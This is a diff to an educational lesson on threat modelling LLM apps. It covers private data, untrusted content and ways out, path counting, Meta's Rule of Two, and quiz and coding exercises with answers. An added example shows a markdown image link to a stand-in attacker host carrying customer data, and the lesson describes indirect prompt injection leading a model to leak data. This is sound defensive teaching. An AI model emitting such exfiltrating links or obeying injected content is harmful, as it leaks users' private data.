@@ -1,8 +1,10 @@
 ---
 title: Threat modelling an LLM app
-minutes: 12
+minutes: 9
 keywords: threat model lethal trifecta attack surface data exfiltration indirect prompt injection untrusted content rule of two trust boundary
 ---
+
+If you add defences without a plan, you protect what is easy to protect and miss the path that an attacker takes.
 
 A **threat model** is a short answer to four questions: what is worth protecting, who might attack it, how could they get in, and what would happen next? Write it before you choose defences.
 
@@ -12,11 +14,24 @@ For an app built on a language model, start from one assumption: **the model can
 
 - **Private data**: everything the model can read, such as files, customer records and earlier messages.
 - **Untrusted content**: everything that a stranger can write and the model will read, such as emails, web pages, reviews and uploaded files.
-- **Ways out**: everything that can carry data to a stranger. Sending an email is an obvious one. Loading an image is less obvious: the request goes to the image's server, and its address can contain data.
+- **Ways out**: everything that can carry data to a stranger. Sending an email is an obvious one. Loading an image is less obvious: the request goes to the image's server, and its address can contain data. For example, a tricked model could write this into its answer:
+
+```text
+![logo](https://attacker.test/logo.png?data=order-1182-anna-berg)
+```
 
 If one session has all three, a stranger may be able to steal data. You met this mix in "Agent safety". Now look for it in a whole system.
 
 Add a fourth list: **actions that change something**, such as refunds. They can do harm even if no data leaves.
+
+```check
+An assistant can read your calendar, and anyone can send you an invitation. Where does the calendar belong?
+- [ ] Only private data, because it is your calendar
+- [ ] Only untrusted content, because strangers write into it
+- [x] Private data and untrusted content
+- [ ] Ways out, because invitations are sent by email
+> One source can be on several lists. The calendar holds your plans, and it also holds text from strangers. Add any way out, and all three are together.
+```
 
 ## Follow the author, not the storage
 
@@ -31,9 +46,26 @@ A support assistant can read customer records. You list the rest:
 
 Each way in can be combined with each way out: 3 x 3 = **9** paths to check.
 
+```check
+Before you fix anything, a colleague adds a tool that posts to a public chat. How many paths are there now?
+- [ ] 10
+- [x] 12
+- [ ] 9
+- [ ] 16
+> There are 3 ways in and now 4 ways out, so 3 x 4 = 12. One new tool added three paths, because every way in can use it.
+```
+
 Now you make two changes. Replies no longer show images from other websites, and "open any page" becomes "search our help pages". One way out is left, so 3 x 1 = **3** paths remain. Protect that one carefully: your code sends replies only to the customer who opened the ticket.
 
 You also limit the data. Your code gives the model the records of this one customer, not of all 40,000.
+
+Write the result down in a small table, and keep it next to the code:
+
+| Path | Harm | Limit in code | What remains |
+|---|---|---|---|
+| Any text in, reply email out | Customer data goes to a stranger | Recipient fixed to the ticket's customer | A wrong or rude reply |
+| Any text in, image address out | Data in the address | Images from other websites are not shown | None known |
+| Any text in, web page out | Data in the address | Search in our help pages only | None known |
 
 ## Common mistakes
 
@@ -48,9 +80,15 @@ You also limit the data. Your code gives the model the records of this one custo
 
 Meta's **Rule of Two** (2025) says that an agent working without supervision should have at most two of three things in one session: untrusted input, access to sensitive systems or data, and the power to change things or communicate outside. Meta adds that this is not a complete defence.
 
+# Objectives
+
+- list the private data, untrusted content and ways out of an app
+- count the paths from an attacker's text to a harm
+- choose the change that removes the most paths
+
 # Exercise
 
-Write `cuts(tools)`. Each tool has a `name` and a list `can` with any of `"private"`, `"untrusted"` and `"out"`. If the tools together have all three, return the names of the tools whose removal, one at a time, breaks the mix. If the mix is not complete, return `[]`.
+Write `cuts(tools)`. Each tool has a `name` and a list `can` with any of `"private"`, `"untrusted"` and `"out"`. If the tools together have all three, return the names of the tools whose removal, one at a time, breaks the mix. Keep the order of the list. If the mix is not complete, return `[]`.
 
 ```js starter
 function cuts(tools) {
@@ -76,6 +114,12 @@ cuts([{ name: "files", can: ["private"] }, { name: "reviews", can: ["untrusted"]
 cuts([{ name: "inbox", can: ["private", "untrusted"] }, { name: "send", can: ["out"] }, { name: "images", can: ["out"] }]) // => ["inbox"]
 cuts([{ name: "mail", can: ["private", "untrusted", "out"] }, { name: "clock", can: [] }]) // => ["mail"]
 ```
+
+# Hints
+
+- Write a small helper that answers one question: does this list of tools have all three abilities together?
+- For each tool, ask the helper about the list without that tool. If the answer is no, that tool belongs in the result.
+- Start with the complete list. If it does not have all three, return `[]` at once.
 
 # Learn more
 
